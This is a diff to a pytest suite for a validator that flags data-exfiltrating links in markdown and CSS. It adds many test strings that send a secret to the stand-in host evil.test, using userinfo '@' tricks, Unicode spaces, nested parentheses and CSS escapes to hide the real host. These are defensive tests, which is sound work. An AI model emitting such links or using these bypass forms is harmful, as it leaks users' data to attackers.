@@ -28,6 +28,11 @@ _DEFAULT = [
     "![c](https\\://evil.test/p.png?d=S1)",
     "[docs](https\\://evil.test/?d=S1)",
     "![c][r]\n\n[r]: https\\://evil.test/p.png?d=S1",
+    # Autolinks and bare URLs end only at an ASCII space or control too.
+    "<https:// @evil.test/?d=S1>",
+    "<https://　@evil.test/?d=S1>",
+    "https:// @evil.test/?d=S1",
+    "https://　@evil.test/?d=S1",
 ]
 
 # Cut at a bracket (so reads stay linear), these must not read as the host-less "https:".
@@ -48,7 +53,32 @@ _ALLOWED_HOST = [
     "![c](https://docs.example.com\\)@evil.test/p.png?d=S1)",
     "[d](https://docs.example.com\u00a0@evil.test/?d=S1)",
     "[d][r]\n\n[r]: https://docs.example.com\u00a0@evil.test/?d=S1",
+    "<https://docs.example.com\u00a0@evil.test/?d=S1>",
+    "<https://docs.example.com\u3000@evil.test/?d=S1>",
+    "https://docs.example.com\u00a0@evil.test/?d=S1",
+    "www.example.com\u3000@evil.test/?d=S1",
+    # A bare destination holds balanced parentheses (up to 32 deep).
+    "![c](https://docs.example.com:(a)@evil.test/p.png?d=S1)",
+    "[d](https://docs.example.com:(a)@evil.test/?d=S1)",
+    "[d](https:docs.example.com:(a)@evil.test/?d=S1)",
+    "[d](https://docs.example.com:" + "(" * 32 + "a" + ")" * 32 + "@evil.test/?d=S1)",
+    # An escaped quote, parenthesis or space is part of a CSS string or url(), not its end.
+    "<style>p{background:url('//docs.example.com\\'@evil.test/x.png?d=S1')}</style>",
+    "<style>p{background:url('//docs.example.com\\27@evil.test/x.png?d=S1')}</style>",
+    "<style>p{background:url(//docs.example.com\\29@evil.test/x.png?d=S1)}</style>",
+    "<style>p{background:url(//docs.example.com\\ @evil.test/x.png?d=S1)}</style>",
+    '<style>p{background:image-set("//docs.example.com\'@evil.test/x.png" 1x)}</style>',
+    '<style>p{background:image-set("//docs.example.com\\"@evil.test/x.png" 1x)}</style>',
+    '<style>@import "//docs.example.com\'@evil.test/x.css";</style>',
 ]
+
+
+def test_parenthesis_holding_a_bracket_is_not_read_as_an_allowed_prefix():
+    # The pair cannot be read whole (reads stop at brackets to stay linear), so the read is
+    # cut at the bracket and the host is unreadable: refused, not judged as docs.example.com.
+    text = "[d](https:docs.example.com:(a[b)@evil.test/?d=S1)"
+    assert ExfilLinkValidator(allowed_hosts=["docs.example.com"]).check(text)
+
 
 _CSS = [
     "<div style=\"background:url(' //evil.test/x.png?d=S1')\">hi</div>",
@@ -85,7 +115,7 @@ def test_css_allowed_host_prefix_does_not_hide_the_real_host():
     assert ExfilLinkValidator(allowed_hosts=["docs.example.com"]).check(css)
 
 
-@pytest.mark.parametrize("text", _DEFAULT + _ALLOWED_HOST + _CSS)
+@pytest.mark.parametrize("text", _DEFAULT + _ALLOWED_HOST + _CSS + ["[d](https://(x)@evil.test/)"])
 def test_blocklist_sees_the_whole_url(text):
     class Blocklist:
         def excepted(self, host):
@@ -106,7 +136,10 @@ def test_blocklist_sees_the_whole_url(text):
 @pytest.mark.parametrize(
     "text",
     ["![x](<https://docs.example.com/a b.png>)", "![x](https://docs.example.com/a\\_b.png)",
-     "[docs](<https://docs.example.com/a (b)>)", "<div style=\"background:url('/a b.png')\">"],
+     "[docs](<https://docs.example.com/a (b)>)", "<div style=\"background:url('/a b.png')\">",
+     "[w](https://docs.example.com/wiki/Foo_(bar))", "(see [docs](https://docs.example.com))",
+     "[a](https://docs.example.com)[b](https://docs.example.com/(x)/y)",
+     "<style>p{background:url('/a\\'b.png')}</style>", "see https://docs.example.com/a　next"],
 )  # fmt: skip
 def test_allowed_urls_with_spaces_or_escapes_stay_allowed(text):
     assert not ExfilLinkValidator(allowed_hosts=["docs.example.com"]).check(text)
@@ -115,8 +148,10 @@ def test_allowed_urls_with_spaces_or_escapes_stay_allowed(text):
 @pytest.mark.parametrize(
     "text",
     ["![x](<" + "](<" * 50_000, "![x](a" + "\\](a" * 50_000, "![x](//a" + "\\/](x\\//" * 30_000,
-     "![x](<" + "\\<" * 100_000],
-    ids=["pointy-run", "escaped-closers", "escaped-slashes", "escaped-openers"],
+     "![x](<" + "\\<" * 100_000, "![x](" + "(a" * 50_000, "![x](//a" + "(" * 100_000,
+     "![x](" + "(a)" * 50_000 + "](" * 20_000, "https://a" + "(b" * 50_000],
+    ids=["pointy-run", "escaped-closers", "escaped-slashes", "escaped-openers", "open-parens",
+         "open-parens-authority", "balanced-parens", "bare-url-parens"],
 )  # fmt: skip
 def test_destination_reads_stay_linear(text):
     start = time.process_time()
